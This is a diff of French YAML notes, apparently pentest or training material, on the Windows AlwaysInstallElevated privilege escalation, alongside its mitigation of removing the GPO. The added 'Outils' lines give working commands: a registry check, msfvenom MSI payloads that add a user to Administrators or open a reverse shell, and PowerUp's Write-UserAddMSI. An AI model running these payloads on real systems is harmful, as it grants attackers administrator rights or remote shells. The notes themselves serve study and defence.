@@ -46,5 +46,7 @@ sections:
       - "**Parade** : retirer la GPO qui pose la clé machine — sans elle, l'attaque est morte."
   - titre: Outils
     points:
-      - "`powerup.bat` ou `Get-AlwaysInstallElevated` pour la vérification."
-      - "`msfvenom -p windows/x64/exec CMD='...' -f msi > payload.msi` puis `msiexec /q /i payload.msi`."
+
+      - "Vérifier : `reg query HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated` et la même clé sous `HKCU` — deux `0x1` ; PowerUp `Get-RegistryAlwaysInstallElevated` (ou `Invoke-PrivescAudit`)."
+      - "`msfvenom -p windows/x64/exec CMD='net localgroup administrators utilisateur /add' -f msi > payload.msi` puis `msiexec /quiet /qn /i payload.msi` — exécuté en SYSTEM, sans élévation ; `-p windows/x64/shell_reverse_tcp LHOST=… LPORT=… -f msi` pour un shell."
+      - "Sans msfvenom : PowerUp `Write-UserAddMSI` génère `UserAdd.msi` (ajoute l'utilisateur courant au groupe Administrateurs), à lancer par `msiexec /q /i UserAdd.msi`."
